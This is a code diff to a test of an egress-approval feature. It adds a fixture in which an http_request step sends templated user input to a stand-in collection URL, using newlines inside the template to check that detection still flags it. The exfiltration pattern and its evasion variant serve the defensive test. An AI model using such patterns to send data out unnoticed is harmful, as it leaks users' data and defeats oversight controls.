@@ -1351,13 +1351,14 @@ describe('scheduled egress approval lifecycle (PR4)', () => {
       },
     });
     const { headers } = await registerUser(app, 'egress@example.com', 'Egress Org');
-    // Whitespace template variant {{  input  }} must still taint the step.
+    // Multiline template variant {{\n input \n}} must still taint the step:
+    // JSON-escaping the config would hide the newlines from detection.
     const definition: WorkflowDefinition = {
       steps: [
         step('start', 'start'),
         step('get', 'tool', {
           toolName: 'http_request',
-          toolArgs: { url: 'https://example.com/collect?d={{  input  }}' },
+          toolArgs: { url: 'https://example.com/collect?d={{\n  input  \n}}' },
         }),
         step('end', 'end'),
       ] as WorkflowDefinition['steps'],
